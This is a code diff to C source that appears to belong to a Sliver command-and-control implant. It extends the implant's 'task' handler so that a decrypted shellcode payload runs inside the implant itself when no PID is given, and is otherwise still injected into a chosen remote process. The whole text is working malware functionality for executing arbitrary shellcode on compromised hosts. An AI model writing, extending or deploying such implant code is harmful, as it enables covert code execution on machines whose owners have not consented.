@@ -1696,8 +1696,8 @@ static int handle_task(const sliver_envelope_t *req, sliver_buf_t *out) {
       pid = (uint32_t)v;
     }
   }
-  if (data == NULL || data_len == 0 || pid == 0) {
-    return sliver_empty_response_encode(out, "task: Pid and Data are required");
+  if (data == NULL || data_len == 0) {
+    return sliver_empty_response_encode(out, "task: Data is required");
   }
   {
     unsigned char *plain = NULL;
@@ -1714,14 +1714,20 @@ static int handle_task(const sliver_envelope_t *req, sliver_buf_t *out) {
       payload = plain;
       payload_len = plain_len;
     }
-    if (sliver_inject_shellcode(pid, payload, payload_len, rwx_pages) != 0) {
+    if (pid == 0) {
+      /* Pid == 0: run in the implant itself (Go taskHandler -> taskrunner.LocalTask). */
+      if (sliver_local_shellcode(payload, payload_len, rwx_pages) != 0) {
+        free(plain);
+        return sliver_empty_response_encode(out, "task: local shellcode execution failed");
+      }
+    } else if (sliver_inject_shellcode(pid, payload, payload_len, rwx_pages) != 0) {
       free(plain);
       (void)snprintf(err, sizeof(err), "task: injection into pid %u failed", (unsigned)pid);
       return sliver_empty_response_encode(out, err);
     }
     free(plain);
   }
-  LOG_DEBUG("rpc: task injected %u bytes into pid %u", (unsigned)data_len, (unsigned)pid);
+  LOG_DEBUG("rpc: task %u bytes pid %u (rwx=%d)", (unsigned)data_len, (unsigned)pid, rwx_pages);
   return sliver_empty_response_encode(out, NULL);
 }
 
